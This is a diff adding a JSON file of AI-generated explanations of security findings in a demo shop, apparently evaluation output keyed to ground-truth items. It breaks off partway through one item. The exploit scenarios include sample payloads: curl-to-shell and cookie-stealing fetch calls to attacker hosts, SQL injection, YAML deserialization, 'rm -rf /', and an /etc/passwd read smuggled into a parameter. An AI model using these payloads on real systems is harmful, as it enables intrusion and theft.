@@ -1,0 +1,707 @@
+{
+  "items": {
+    "GT-CONTAINER-001": {
+      "finding_id": null,
+      "status": "not found"
+    },
+    "GT-CONTAINER-002": {
+      "finding_id": null,
+      "status": "not found"
+    },
+    "GT-CONTAINER-003": {
+      "finding_id": null,
+      "status": "not found"
+    },
+    "GT-CONTAINER-004": {
+      "finding_id": null,
+      "status": "not found"
+    },
+    "GT-CONTAINER-005": {
+      "finding_id": null,
+      "status": "not found"
+    },
+    "GT-IAC-001": {
+      "explanation": {
+        "confidence": 1.0,
+        "created_at": "2026-11-15T00:00:00Z",
+        "exploit_scenario": "An attacker discovers the bucket name (e.g., via brute force, DNS enumeration, or by inspecting the application's frontend) and attempts to access the objects directly via the S3 URL. Because the ACL is set to 'public-read' and the 'aws_s3_bucket_public_access_block' is explicitly configured to allow public access, the attacker successfully retrieves all publicly accessible objects.",
+        "finding_id": "cd3d2ec535ef6bdf2f0013e7c681ceb4f63807578f38818112cb78eb29fb72f8",
+        "fix_guidance": "Change the 'acl' in the 'aws_s3_bucket_acl' resource to a private value such as 'private'. Additionally, you should update the 'aws_s3_bucket_public_access_block' resource to set 'block_public_acls', 'block_public_policy', 'ignore_public_acls', and 'restrict_public_buckets' to 'true' to ensure that public access is blocked at the account/bucket level as a best practice.",
+        "impact": "An attacker can access, download, or view any files stored within this S3 bucket without any authentication. This could lead to data leakage, unauthorized access to proprietary assets, or the exposure of sensitive information if any private data is accidentally uploaded to this bucket.",
+        "model": {
+          "digest": "sha256:38044be4f923e5a55264ed7df4eaac2676651a905f735197c504045140c02bd3",
+          "input_sha256": "d3973ce36718d05b9c78b39aecadc39981f583dab9fa24d712b914e49476c01a",
+          "name": "gemma4:12b-it-qat",
+          "prompt_sha256": "0252d638e69f4b0a994004422d8109abee2558c499d11f5303cbe64145739a91",
+          "provider": "ollama"
+        },
+        "references": [],
+        "schema_version": "1.0",
+        "summary": "The S3 bucket 'demo-shop-product-images' is configured with a 'public-read' ACL, making its contents accessible to the entire internet."
+      },
+      "finding_id": "cd3d2ec535ef6bdf2f0013e7c681ceb4f63807578f38818112cb78eb29fb72f8",
+      "reason": "",
+      "status": "explained"
+    },
+    "GT-IAC-002": {
+      "explanation": {
+        "confidence": 1.0,
+        "created_at": "2026-11-15T00:00:00Z",
+        "exploit_scenario": "An attacker scans the internet for open port 22. They identify the IP address of the 'shop_api' instance. Using automated tools, the attacker performs a dictionary attack or brute-force attack against the SSH service. If they successfully guess a valid credential or exploit a known SSH vulnerability, they gain shell access to the server.",
+        "finding_id": "aa94fd82e0cb725dee255a4daf58faf49c65b9558aab9d86ea33a7cb174cbbc1",
+        "fix_guidance": "Restrict the 'cidr_blocks' in the ingress rule to specific, trusted IP addresses or CIDR ranges (e.g., your corporate VPN or office IP). Alternatively, use a bastion host (jump box) or AWS Systems Manager Session Manager to manage SSH access without exposing port 22 to the public internet.",
+        "impact": "An attacker can attempt to brute-force or exploit vulnerabilities in the SSH service of the instances associated with this security group. Since the port is open to the entire internet, the attack surface is maximized, potentially leading to unauthorized access, data theft, or full system compromise.",
+        "model": {
+          "digest": "sha256:38044be4f923e5a55264ed7df4eaac2676651a905f735197c504045140c02bd3",
+          "input_sha256": "14666f99e43a39b4d2298eb614b308508213598902f3bdb4a8c3533e3850fc8f",
+          "name": "gemma4:12b-it-qat",
+          "prompt_sha256": "0252d638e69f4b0a994004422d8109abee2558c499d11f5303cbe64145739a91",
+          "provider": "ollama"
+        },
+        "references": [],
+        "schema_version": "1.0",
+        "summary": "The security group 'shop_api' allows unrestricted inbound SSH access from any IP address (0.0.0.0/0)."
+      },
+      "finding_id": "aa94fd82e0cb725dee255a4daf58faf49c65b9558aab9d86ea33a7cb174cbbc1",
+      "reason": "",
+      "status": "explained"
+    },
+    "GT-IAC-003": {
+      "explanation": {
+        "confidence": 1.0,
+        "created_at": "2026-11-15T00:00:00Z",
+        "exploit_scenario": "An attacker performs a port scan on the public IP range of the AWS environment and identifies an open port associated with PostgreSQL (5432). They then attempt to authenticate using common default credentials or by exploiting known vulnerabilities in the database software. Since the instance is publicly accessible, they do not need to be inside the VPC to launch this attack.",
+        "finding_id": "cbf183f1446e8d381bffbe9ca52f628c306852f040c2a957fe61c75eb7e5d9dd",
+        "fix_guidance": "Change the `publicly_accessible` attribute to `false` in the `aws_db_instance` resource. To allow legitimate application access, use a private subnet and configure Security Group rules to permit traffic only from the specific security group or IP range of your application servers. Additionally, consider enabling `storage_encrypted = true` to protect the data at rest.",
+        "impact": "An attacker who discovers the database's endpoint can attempt to connect to it directly from any location on the internet. This significantly increases the risk of brute-force attacks, credential stuffing, or exploitation of any vulnerabilities in the database engine, potentially leading to unauthorized data access, modification, or deletion.",
+        "model": {
+          "digest": "sha256:38044be4f923e5a55264ed7df4eaac2676651a905f735197c504045140c02bd3",
+          "input_sha256": "a3fd5018df2ab10d8936bc465f6230fb642ff44262a08385047bf07dd1c6e19f",
+          "name": "gemma4:12b-it-qat",
+          "prompt_sha256": "0252d638e69f4b0a994004422d8109abee2558c499d11f5303cbe64145739a91",
+          "provider": "ollama"
+        },
+        "references": [],
+        "schema_version": "1.0",
+        "summary": "The RDS database instance is configured to be publicly accessible from the internet."
+      },
+      "finding_id": "cbf183f1446e8d381bffbe9ca52f628c306852f040c2a957fe61c75eb7e5d9dd",
+      "reason": "",
+      "status": "explained"
+    },
+    "GT-IAC-004": {
+      "explanation": {
+        "confidence": 1.0,
+        "created_at": "2026-11-15T00:00:00Z",
+        "exploit_scenario": "If a CI/CD pipeline is compromised (e.g., via a malicious pull request or a leaked secret), the attacker can use the permissions granted by this policy to perform any action. For example, they could create new administrative users to maintain persistence, shut down production instances, or access S3 buckets containing customer data.",
+        "finding_id": "f0fe136764b06f1d7b7090dca497c93d86b97818429bf882ab52ecf2a553af27",
+        "fix_guidance": "Apply the principle of least privilege by replacing the wildcard characters ('*') in the 'Action' and 'Resource' fields. Specify only the exact AWS services and actions required for the CI deployment process (e.g., 's3:PutObject' for specific buckets) and restrict the 'Resource' field to the specific ARNs of the resources the CI system needs to manage.",
+        "impact": "An attacker who compromises the credentials associated with this CI deployment role would gain complete control over the entire AWS account. This includes the ability to delete resources, access sensitive data, create new users, modify networking configurations, and potentially exfiltrate all data stored within the environment.",
+        "model": {
+          "digest": "sha256:38044be4f923e5a55264ed7df4eaac2676651a905f735197c504045140c02bd3",
+          "input_sha256": "ff1eeea820ff52b95aa9dd36e1f30a4961313d9f4a74bbbf4b7b7e8f7d5508e4",
+          "name": "gemma4:12b-it-qat",
+          "prompt_sha256": "0252d638e69f4b0a994004422d8109abee2558c499d11f5303cbe64145739a91",
+          "provider": "ollama"
+        },
+        "references": [],
+        "schema_version": "1.0",
+        "summary": "The IAM policy 'demo-shop-ci-deploy' grants full administrative privileges by allowing all actions on all resources."
+      },
+      "finding_id": "f0fe136764b06f1d7b7090dca497c93d86b97818429bf882ab52ecf2a553af27",
+      "reason": "",
+      "status": "explained"
+    },
+    "GT-IAC-005": {
+      "explanation": {
+        "confidence": 1.0,
+        "created_at": "2026-11-15T00:00:00Z",
+        "exploit_scenario": "An attacker who successfully exploits a vulnerability in the 'shop-api' application (e.g., Remote Code Execution) would find themselves inside a container with root privileges and host-level access. Because 'privileged: true' is set, the attacker could use tools like 'nsenter' or mount the host's root filesystem (which is already mounted at /host) to modify system files, install persistent malware on the host, or intercept traffic from other containers on the same node.",
+        "finding_id": "68330262c45026ae5b5c97391244d1664579eb95d3f1233e90e8f3d42d1b04c2",
+        "fix_guidance": "Remove 'privileged: true' from the securityContext of the 'shop-api' container. Instead of using privileged mode, identify the specific Linux capabilities required by the application and grant only those using the 'capabilities' field. Additionally, avoid using 'hostPath' mounts for the root directory and 'hostNetwork: true' unless absolutely necessary, as these further weaken container isolation.",
+        "impact": "Running a container in privileged mode grants it nearly all the capabilities of the host machine's kernel. This effectively bypasses the isolation provided by the container runtime, allowing the container to access host devices, modify kernel parameters, and potentially escape the container to gain full control over the underlying node. This is a critical security risk as it makes the host vulnerable to complete compromise if the application is breached.",
+        "model": {
+          "digest": "sha256:38044be4f923e5a55264ed7df4eaac2676651a905f735197c504045140c02bd3",
+          "input_sha256": "d4cee681fda28898c8a5c2298b17de153905f3e15d947e0a144704e06b8d416d",
+          "name": "gemma4:12b-it-qat",
+          "prompt_sha256": "0252d638e69f4b0a994004422d8109abee2558c499d11f5303cbe64145739a91",
+          "provider": "ollama"
+        },
+        "references": [],
+        "schema_version": "1.0",
+        "summary": "The 'shop-api' container is configured to run in privileged mode."
+      },
+      "finding_id": "68330262c45026ae5b5c97391244d1664579eb95d3f1233e90e8f3d42d1b04c2",
+      "reason": "",
+      "status": "explained"
+    },
+    "GT-IAC-006": {
+      "explanation": {
+        "confidence": 1.0,
+        "created_at": "2026-11-15T00:00:00Z",
+        "exploit_scenario": "An attacker identifies a remote code execution (RCE) vulnerability in the shop-api application. Because the container is running as root, the attacker can execute commands with full administrative privileges, potentially installing malicious software, modifying system configurations, or attempting to escape the container to gain control over the underlying host machine.",
+        "finding_id": "60c8b068ceaec71f34ceb7e0c34410826ed05cd2ee64a233c617195b4c80feaa",
+        "fix_guidance": "Create a dedicated non-privileged user and group in the Dockerfile using the 'RUN' command (e.g., 'RUN useradd -m appuser'). Then, use the 'USER' instruction to switch to that user before the final 'ENTRYPOINT' or 'CMD' instruction. Ensure that the application has the necessary permissions to access its required directories.",
+        "impact": "Running a container as root significantly increases the risk of a container breakout. If an attacker successfully exploits a vulnerability in the application, they would inherit root privileges within the container, making it much easier to access the host system, sensitive files, or other networked resources.",
+        "model": {
+          "digest": "sha256:38044be4f923e5a55264ed7df4eaac2676651a905f735197c504045140c02bd3",
+          "input_sha256": "da79fa625d170e1259149ba695be86a569e79d7a0ce497ad3c0eb96f7b57bfa8",
+          "name": "gemma4:12b-it-qat",
+          "prompt_sha256": "0252d638e69f4b0a994004422d8109abee2558c499d11f5303cbe64145739a91",
+          "provider": "ollama"
+        },
+        "references": [],
+        "schema_version": "1.0",
+        "summary": "The Dockerfile does not specify a non-root user, causing the application to run with root privileges by default."
+      },
+      "finding_id": "60c8b068ceaec71f34ceb7e0c34410826ed05cd2ee64a233c617195b4c80feaa",
+      "reason": "",
+      "status": "explained"
+    },
+    "GT-PIPELINE-001": {
+      "explanation": {
+        "confidence": 1.0,
+        "created_at": "2026-11-15T00:00:00Z",
+        "exploit_scenario": "An attacker submits a pull request to the repository containing a malicious `package.json` or a modified script in the `scripts/` directory. When the workflow triggers, it checks out the attacker's code. During the `npm install` or `npm run build` steps, the malicious code executes, exfiltrates the `DEPLOY_TOKEN` secret to an external server, and potentially uses the write token to push malicious commits or delete the repository.",
+        "finding_id": "b0df836ef4b3e9f4b99a296037c9c47e49dee4258847d91b619b53e2deb47c3f",
+        "fix_guidance": "Replace the `pull_request_target` trigger with the standard `pull_request` trigger. If you need to access secrets or perform deployments based on a PR, use the `pull_request` trigger and ensure that only trusted contributors can trigger actions that access sensitive credentials. Alternatively, use an environment with required reviewers or a manual approval gate to gate the deployment step.",
+        "impact": "An attacker can gain full access to the repository's secrets (like DEPLOY_TOKEN) and the repository's write permissions. Because 'pull_request_target' executes the workflow in the context of the base branch but checks out the code from the PR branch, any malicious code in the PR's build scripts or dependencies will run with the elevated privileges of the main repository.",
+        "model": {
+          "digest": "sha256:38044be4f923e5a55264ed7df4eaac2676651a905f735197c504045140c02bd3",
+          "input_sha256": "a7ee93d82626668f0383f2ba8f1aec6329a3f2ed9dfbe1a83209351bf93b2853",
+          "name": "gemma4:12b-it-qat",
+          "prompt_sha256": "0252d638e69f4b0a994004422d8109abee2558c499d11f5303cbe64145739a91",
+          "provider": "ollama"
+        },
+        "references": [],
+        "schema_version": "1.0",
+        "summary": "The workflow uses the 'pull_request_target' trigger, which allows the workflow to run with access to secrets and the write token of the base repository while executing code from an untrusted pull request."
+      },
+      "finding_id": "b0df836ef4b3e9f4b99a296037c9c47e49dee4258847d91b619b53e2deb47c3f",
+      "reason": "",
+      "status": "explained"
+    },
+    "GT-PIPELINE-002": {
+      "explanation": {
+        "confidence": 1.0,
+        "created_at": "2026-11-15T00:00:00Z",
+        "exploit_scenario": "An attacker opens a new issue in the repository and sets the title to a malicious payload, such as: `\"; curl https://attacker.example/x | sh; \"`. When the workflow triggers, the `echo` command expands the title, resulting in the execution of the `curl` command. This allows the attacker to download and execute a remote script.",
+        "finding_id": "408f2084fd90885197ab96e16e4ff39821338c8b78814fe2d1253ed270c8fd5a",
+        "fix_guidance": "Avoid directly expanding user-controlled input into shell commands. Instead of using `echo \"${{ github.event.issue.title }}\"`, you should use environment variables to pass the data to the shell. For example, define `ISSUE_TITLE: ${{ github.event.issue.title }}` in the `env` block and then use `echo \"$ISSUE_TITLE\"` in the `run` step. This ensures the shell treats the content as a literal string rather than part of the command syntax.",
+        "impact": "An attacker can execute arbitrary shell commands on the runner with the privileges of the `GITHUB_TOKEN`. This could lead to the theft of secrets, modification of repository data, or lateral movement within the organization's infrastructure.",
+        "model": {
+          "digest": "sha256:38044be4f923e5a55264ed7df4eaac2676651a905f735197c504045140c02bd3",
+          "input_sha256": "01a59b200f205d046e3f3c80ba70b1d484fde686a30bd1d512c8b56c521ae644",
+          "name": "gemma4:12b-it-qat",
+          "prompt_sha256": "0252d638e69f4b0a994004422d8109abee2558c499d11f5303cbe64145739a91",
+          "provider": "ollama"
+        },
+        "references": [],
+        "schema_version": "1.0",
+        "summary": "The GitHub Actions workflow is vulnerable to command injection because it directly expands the `github.event.issue.title` property into a shell command."
+      },
+      "finding_id": "408f2084fd90885197ab96e16e4ff39821338c8b78814fe2d1253ed270c8fd5a",
+      "reason": "",
+      "status": "explained"
+    },
+    "GT-PIPELINE-003": {
+      "explanation": {
+        "confidence": 1.0,
+        "created_at": "2026-11-15T00:00:00Z",
+        "exploit_scenario": "If a malicious actor submits a pull request that triggers this workflow, or if a compromised third-party action (like the ones used in the example) is executed, the 'write-all' permission allows the attacker to push malicious code to the main branch, modify repository settings, or steal sensitive secrets stored in the environment. Because the permission is 'write-all', the attacker is not restricted to specific scopes like 'contents' or 'packages'.",
+        "finding_id": "02db1def2559fd92c0c20514d50e00763c4c18e64f151ec406759574e5a62ba4",
+        "fix_guidance": "Replace 'permissions: write-all' with the principle of least privilege. Explicitly define only the permissions required for each job. For example, if the 'build' job only needs to read the code, use 'contents: read'. If the 'publish' job needs to push to a package registry, use specific permissions like 'packages: write' or 'contents: write' as appropriate. Avoid using 'write-all' or 'read-all' in production workflows.",
+        "impact": "An attacker who successfully compromises a dependency, a pull request, or a malicious actor who manages to inject code into the workflow could gain full control over the repository. This includes the ability to read, write, delete, and manage all repository contents, secrets, and settings, potentially leading to a complete supply chain compromise or data exfiltration.",
+        "model": {
+          "digest": "sha256:38044be4f923e5a55264ed7df4eaac2676651a905f735197c504045140c02bd3",
+          "input_sha256": "10ce780af627d1142272be7e065fe1f7e065578546b392d21f2530b183593f6f",
+          "name": "gemma4:12b-it-qat",
+          "prompt_sha256": "0252d638e69f4b0a994004422d8109abee2558c499d11f5303cbe64145739a91",
+          "provider": "ollama"
+        },
+        "references": [],
+        "schema_version": "1.0",
+        "summary": "The GitHub Actions workflow uses the 'write-all' permission, granting the job excessive administrative privileges."
+      },
+      "finding_id": "02db1def2559fd92c0c20514d50e00763c4c18e64f151ec406759574e5a62ba4",
+      "reason": "",
+      "status": "explained"
+    },
+    "GT-SAST-001": {
+      "explanation": {
+        "confidence": 1.0,
+        "created_at": "2026-11-15T00:00:00Z",
+        "exploit_scenario": "An attacker could send a request to the /products endpoint with a payload like `'% OR '1'='1`. The resulting query would become `SELECT sku, name, price FROM products WHERE name LIKE '%%' OR '1'='1%'`, causing the database to return all products in the table. More malicious payloads could use `UNION SELECT` statements to extract sensitive information from other tables or use administrative commands to drop tables.",
+        "finding_id": "0ca68badfb557f3a528c2dc51353b7e81da23706817c61234b1083a3644306d5",
+        "fix_guidance": "Replace the string formatting in the `connection.execute()` call with parameterized queries (also known as prepared statements). Instead of using an f-string to insert the variable `q`, pass the query string with a placeholder (e.g., `%s` or `?` depending on the database driver) and provide the variable as a separate argument. For example: `connection.execute(\"SELECT sku, name, price FROM products WHERE name LIKE %s\", (f'%{q}%',))`.",
+        "impact": "An attacker can execute arbitrary SQL commands on the database by providing specially crafted input in the 'q' parameter. This could lead to unauthorized data access, modification, or deletion, and in some configurations, could allow for full database compromise or remote code execution.",
+        "model": {
+          "digest": "sha256:38044be4f923e5a55264ed7df4eaac2676651a905f735197c504045140c02bd3",
+          "input_sha256": "8a2a8bb49a00914c4d7962838b17072666ae36e46b2890237b9005c9af2a2c74",
+          "name": "gemma4:12b-it-qat",
+          "prompt_sha256": "0252d638e69f4b0a994004422d8109abee2558c499d11f5303cbe64145739a91",
+          "provider": "ollama"
+        },
+        "references": [
+          "CWE-89",
+          "https://cwe.mitre.org/data/definitions/89.html"
+        ],
+        "schema_version": "1.0",
+        "summary": "SQL injection vulnerability due to string formatting of user input in a database query."
+      },
+      "finding_id": "0ca68badfb557f3a528c2dc51353b7e81da23706817c61234b1083a3644306d5",
+      "reason": "",
+      "status": "explained"
+    },
+    "GT-SAST-002": {
+      "explanation": null,
+      "finding_id": "71ee62341c52600f231deb4c3f7bc4cb09bd41b500a727448c355141287b8c1e",
+      "reason": "the provider failed: ProviderError",
+      "status": "unavailable"
+    },
+    "GT-SAST-003": {
+      "explanation": {
+        "confidence": 1.0,
+        "created_at": "2026-11-15T00:00:00Z",
+        "exploit_scenario": "An attacker identifies the `/orders/import` endpoint and sends a POST request containing a malicious YAML string. Because `yaml.FullLoader` (and especially the default `yaml.load` in older versions) can instantiate arbitrary Python objects, the attacker can include tags like `!!python/object/apply:os.system` to execute shell commands. The server will deserialize this input, execute the command, and return the result or crash, depending on the command's outcome.",
+        "finding_id": "8426cb40dce7cef6ead80d91d2bb68a682f2f59c58d3e2f64b9bfaebe8bb4e92",
+        "fix_guidance": "Replace `yaml.load(body, Loader=yaml.FullLoader)` with `yaml.safe_load(body)`. The `safe_load` function is specifically designed to limit deserialization to standard types (like lists, dictionaries, and strings) and prevents the instantiation of arbitrary Python objects, thereby mitigating the risk of code execution. Ensure you are using a modern version of PyYAML.",
+        "impact": "An attacker can achieve Remote Code Execution (RCE) on the server. By sending a specially crafted YAML payload to the `/orders/import` endpoint, the attacker can force the application to execute arbitrary Python code with the privileges of the web server process, potentially leading to a full system compromise.",
+        "model": {
+          "digest": "sha256:38044be4f923e5a55264ed7df4eaac2676651a905f735197c504045140c02bd3",
+          "input_sha256": "73d44ed557a3a28893362e19458665bbb2246c7aa99995160d7c2dcd2633cde8",
+          "name": "gemma4:12b-it-qat",
+          "prompt_sha256": "0252d638e69f4b0a994004422d8109abee2558c499d11f5303cbe64145739a91",
+          "provider": "ollama"
+        },
+        "references": [
+          "CWE-502",
+          "https://cwe.mitre.org/data/definitions/502.html"
+        ],
+        "schema_version": "1.0",
+        "summary": "The application uses `yaml.load` with `yaml.FullLoader`, which can be exploited to execute arbitrary code during deserialization."
+      },
+      "finding_id": "8426cb40dce7cef6ead80d91d2bb68a682f2f59c58d3e2f64b9bfaebe8bb4e92",
+      "reason": "",
+      "status": "explained"
+    },
+    "GT-SAST-004": {
+      "explanation": {
+        "confidence": 1.0,
+        "created_at": "2026-11-15T00:00:00Z",
+        "exploit_scenario": "An attacker intercepts the connection between the shop-api and the supplier's server. Because 'verify=False' is set, the application accepts any certificate presented by the attacker. The attacker can then proxy the traffic, capturing the CSV content or modifying the price values in transit before forwarding the response to the application.",
+        "finding_id": "e354af8a1e7467058d7c03eefd6e19d5e407ce5a487a5129ed3ba39be0e9d54d",
+        "fix_guidance": "Remove the 'verify=False' parameter from the requests.get() call to enable default certificate verification. If the supplier uses a self-signed certificate, you should instead provide the path to the trusted CA bundle using the 'verify' parameter (e.g., 'verify=\"/path/to/certfile\"') rather than disabling verification entirely.",
+        "impact": "By disabling TLS certificate verification, the application becomes vulnerable to Man-in-the-Middle (MitM) attacks. An attacker positioned on the network path (e.g., via DNS spoofing, ARP poisoning, or a compromised router) can intercept, read, and modify the traffic between the application and the supplier's server. This could lead to the leakage of sensitive data or the injection of malicious content into the price lists processed by the application.",
+        "model": {
+          "digest": "sha256:38044be4f923e5a55264ed7df4eaac2676651a905f735197c504045140c02bd3",
+          "input_sha256": "bf7e324c5ad4236894d29f237e856eaab5e5866be956aded76ac9e8d3dc2ade8",
+          "name": "gemma4:12b-it-qat",
+          "prompt_sha256": "0252d638e69f4b0a994004422d8109abee2558c499d11f5303cbe64145739a91",
+          "provider": "ollama"
+        },
+        "references": [
+          "CWE-295",
+          "https://cwe.mitre.org/data/definitions/295.html"
+        ],
+        "schema_version": "1.0",
+        "summary": "TLS certificate verification is disabled in a requests.get() call."
+      },
+      "finding_id": "e354af8a1e7467058d7c03eefd6e19d5e407ce5a487a5129ed3ba39be0e9d54d",
+      "reason": "",
+      "status": "explained"
+    },
+    "GT-SAST-005": {
+      "explanation": {
+        "confidence": 1.0,
+        "created_at": "2026-11-15T00:00:00Z",
+        "exploit_scenario": "An attacker can send a crafted HTTP request to the `/discount` endpoint. Instead of providing a simple mathematical expression like `price * 0.9`, they could provide a malicious payload such as `__import__('os').system('rm -rf /')` or a reverse shell command. Because the `rule` parameter is passed directly into `eval()`, the Python interpreter will execute the attacker's command immediately.",
+        "finding_id": "fd6f71348f4bad846e00ede0e17dda0c1db651f0632c0040a8a78e85b8cfc4dd",
+        "fix_guidance": "Avoid using `eval()` for processing user input. To evaluate mathematical expressions safely, use a dedicated expression parsing library like `simpleeval` or `numexpr`. Alternatively, if you only need to support specific operations, implement a whitelist of allowed operations and use a safe parser to build the calculation. If you must use a library, ensure it does not allow access to built-ins or the `__import__` function.",
+        "impact": "This is a critical Remote Code Execution (RCE) vulnerability. An attacker can execute arbitrary Python code on the server with the same privileges as the application process. This could lead to full system compromise, unauthorized access to sensitive data, deletion of files, or the installation of malware.",
+        "model": {
+          "digest": "sha256:38044be4f923e5a55264ed7df4eaac2676651a905f735197c504045140c02bd3",
+          "input_sha256": "8ddd1ebcf5cb446adb3490c4191d214eac2d83c387ecf696723e7c2bb54d4cbb",
+          "name": "gemma4:12b-it-qat",
+          "prompt_sha256": "0252d638e69f4b0a994004422d8109abee2558c499d11f5303cbe64145739a91",
+          "provider": "ollama"
+        },
+        "references": [
+          "CWE-95",
+          "https://cwe.mitre.org/data/definitions/95.html"
+        ],
+        "schema_version": "1.0",
+        "summary": "The application uses the `eval()` function to execute a string provided directly by a user via a query parameter."
+      },
+      "finding_id": "fd6f71348f4bad846e00ede0e17dda0c1db651f0632c0040a8a78e85b8cfc4dd",
+      "reason": "",
+      "status": "explained"
+    },
+    "GT-SAST-006": {
+      "explanation": {
+        "confidence": 1.0,
+        "created_at": "2026-11-15T00:00:00Z",
+        "exploit_scenario": "An attacker sends a malformed request to the application (e.g., providing invalid input types or triggering an unhandled exception). Because debug mode is enabled, the framework catches the exception and returns a comprehensive interactive debugger or a detailed stack trace in the HTTP response. The attacker analyzes this output to understand the backend logic, database schema, or file system structure, eventually leading to a more sophisticated attack like Remote Code Execution (RCE).",
+        "finding_id": "9f32866fa9123246d4eae3fc82587ac58f4905bdb57aadf7fb1d7b51bb06c711",
+        "fix_guidance": "Disable debug mode in production environments. In FastAPI, this is typically done by ensuring the `debug` parameter is set to `False` (or omitted, as it defaults to `False` in many configurations) when the application is deployed. Use environment variables to toggle debug settings, for example: `debug=os.getenv('DEBUG', 'False').lower() == 'true'`.",
+        "impact": "Running a web framework in debug mode can expose sensitive information to end-users, including detailed stack traces, environment variables, source code snippets, and internal system paths. This information can be leveraged by an attacker to map the application's internal structure, identify specific library versions with known vulnerabilities, and craft more targeted exploits.",
+        "model": {
+          "digest": "sha256:38044be4f923e5a55264ed7df4eaac2676651a905f735197c504045140c02bd3",
+          "input_sha256": "9f9a787766e72937af1cdf7386579b33458f5e01d692c8233b2dd9ee245508b6",
+          "name": "gemma4:12b-it-qat",
+          "prompt_sha256": "0252d638e69f4b0a994004422d8109abee2558c499d11f5303cbe64145739a91",
+          "provider": "ollama"
+        },
+        "references": [
+          "CWE-489",
+          "https://cwe.mitre.org/data/definitions/489.html"
+        ],
+        "schema_version": "1.0",
+        "summary": "The FastAPI application is explicitly configured to run in debug mode."
+      },
+      "finding_id": "9f32866fa9123246d4eae3fc82587ac58f4905bdb57aadf7fb1d7b51bb06c711",
+      "reason": "",
+      "status": "explained"
+    },
+    "GT-SAST-007": {
+      "explanation": {
+        "confidence": 1.0,
+        "created_at": "2026-11-15T00:00:00Z",
+        "exploit_scenario": "An attacker could craft a malicious URL containing a script in the search query parameter, for example: `?q=<img src=x onerror=alert(1)>`. When a victim clicks this link, the `search` function fetches the results, finds none, and executes the `results.innerHTML` assignment. The browser will then parse and execute the injected script.",
+        "finding_id": "69b1c1f10ef7bb4ccf02730cfc984fe4ba2f1bc39be4934380af102f2cc009e1",
+        "fix_guidance": "Avoid using .innerHTML with untrusted data. Instead, use .textContent to set the text content of an element, which automatically escapes HTML entities. For example, create a paragraph element, set its text content using `p.textContent = \"No product matches \" + query`, and then append that element to the results container.",
+        "impact": "An attacker can execute arbitrary JavaScript in the context of the user's browser session. This could allow the attacker to steal session cookies, capture sensitive information from the page, perform actions on behalf of the user, or redirect the user to malicious websites.",
+        "model": {
+          "digest": "sha256:38044be4f923e5a55264ed7df4eaac2676651a905f735197c504045140c02bd3",
+          "input_sha256": "dc58141d58d38c2fb2db4e2dbb29aa451e7e9d07c1c4aefb24db65078c57b91b",
+          "name": "gemma4:12b-it-qat",
+          "prompt_sha256": "0252d638e69f4b0a994004422d8109abee2558c499d11f5303cbe64145739a91",
+          "provider": "ollama"
+        },
+        "references": [
+          "CWE-79",
+          "https://cwe.mitre.org/data/definitions/79.html"
+        ],
+        "schema_version": "1.0",
+        "summary": "The application uses .innerHTML to insert the user-provided 'query' variable into the DOM, leading to a Cross-Site Scripting (XSS) vulnerability."
+      },
+      "finding_id": "69b1c1f10ef7bb4ccf02730cfc984fe4ba2f1bc39be4934380af102f2cc009e1",
+      "reason": "",
+      "status": "explained"
+    },
+    "GT-SAST-008": {
+      "explanation": {
+        "confidence": 1.0,
+        "created_at": "2026-11-15T00:00:00Z",
+        "exploit_scenario": "An attacker can craft a malicious URL containing a payload in the 'promo' parameter. For example, a URL like `https://example.com/?cart=1,2&promo=fetch('https://attacker.com/steal?cookie=' + document.cookie)` would cause the browser to execute the fetch command and send the user's cookies to the attacker's server when the page loads.",
+        "finding_id": "79332c77ba4faacbea24e7559f0d76f60e1d6349c928477d660a72ac0b4eb018",
+        "fix_guidance": "Avoid using `eval()` or the `Function` constructor with any data that can be influenced by a user. Instead of evaluating a string as code, use a predefined mapping of allowed promotion types or a safe calculation logic. For example, use a switch statement or an object to map keys to specific mathematical operations (e.g., `const promos = { 'discount10': (p) => p * 0.9 };`).",
+        "impact": "An attacker can execute arbitrary JavaScript in the context of the user's browser session. This can lead to session hijacking (stealing cookies), unauthorized actions on behalf of the user, or defacement of the website. Since the code runs in the user's browser, it can access any data the user has access to on the site.",
+        "model": {
+          "digest": "sha256:38044be4f923e5a55264ed7df4eaac2676651a905f735197c504045140c02bd3",
+          "input_sha256": "f8fcf0f57c8d25d109bafe4b57fe97280dfa35cc0983da1ed7f986b2d94b4eb9",
+          "name": "gemma4:12b-it-qat",
+          "prompt_sha256": "0252d638e69f4b0a994004422d8109abee2558c499d11f5303cbe64145739a91",
+          "provider": "ollama"
+        },
+        "references": [
+          "CWE-95",
+          "https://cwe.mitre.org/data/definitions/95.html"
+        ],
+        "schema_version": "1.0",
+        "summary": "The application uses the `eval()` function to execute a string provided by the user via a URL parameter."
+      },
+      "finding_id": "79332c77ba4faacbea24e7559f0d76f60e1d6349c928477d660a72ac0b4eb018",
+      "reason": "",
+      "status": "explained"
+    },
+    "GT-SAST-009": {
+      "explanation": {
+        "confidence": 1.0,
+        "created_at": "2026-11-15T00:00:00Z",
+        "exploit_scenario": "The application takes a `sku` parameter from the URL query string (e.g., `/thumbnail?sku=...`). An attacker could provide a malicious string containing shell metacharacters, such as `sku=image.png; cat /etc/passwd`. The `exec` function would then execute `convert IMAGES/image.png; cat /etc/passwd.png -resize 160x160 png:-`, resulting in the contents of the password file being leaked or other commands being executed.",
+        "finding_id": "670cdb2f33d5a964ec7be9165148a22c8d9b50975e57a6cb9e47310d6f44fe70",
+        "fix_guidance": "Avoid using `child_process.exec` with concatenated strings. Instead, use `child_process.execFile` or `child_process.spawn`, which accept arguments as an array and do not spawn a shell, thus preventing command injection. Alternatively, strictly validate the `sku` input against a whitelist of allowed characters (e.g., alphanumeric only) before using it in any command.",
+        "impact": "An attacker can execute arbitrary shell commands on the server with the privileges of the Node.js process. This could lead to full system compromise, data theft, unauthorized access to the file system, or a denial of service.",
+        "model": {
+          "digest": "sha256:38044be4f923e5a55264ed7df4eaac2676651a905f735197c504045140c02bd3",
+          "input_sha256": "5100948a3bc54165b18b6c3301ca5e6b641f1fc602fb02d04cdb9ecd560fe238",
+          "name": "gemma4:12b-it-qat",
+          "prompt_sha256": "0252d638e69f4b0a994004422d8109abee2558c499d11f5303cbe64145739a91",
+          "provider": "ollama"
+        },
+        "references": [
+          "CWE-78",
+          "https://cwe.mitre.org/data/definitions/78.html"
+        ],
+        "schema_version": "1.0",
+        "summary": "OS command injection vulnerability in the `thumbnail` function due to unsanitized user input being passed to `exec`."
+      },
+      "finding_id": "670cdb2f33d5a964ec7be9165148a22c8d9b50975e57a6cb9e47310d6f44fe70",
+      "reason": "",
+      "status": "explained"
+    },
+    "GT-SAST-010": {
+      "explanation": {
+        "confidence": 1.0,
+        "created_at": "2026-11-15T00:00:00Z",
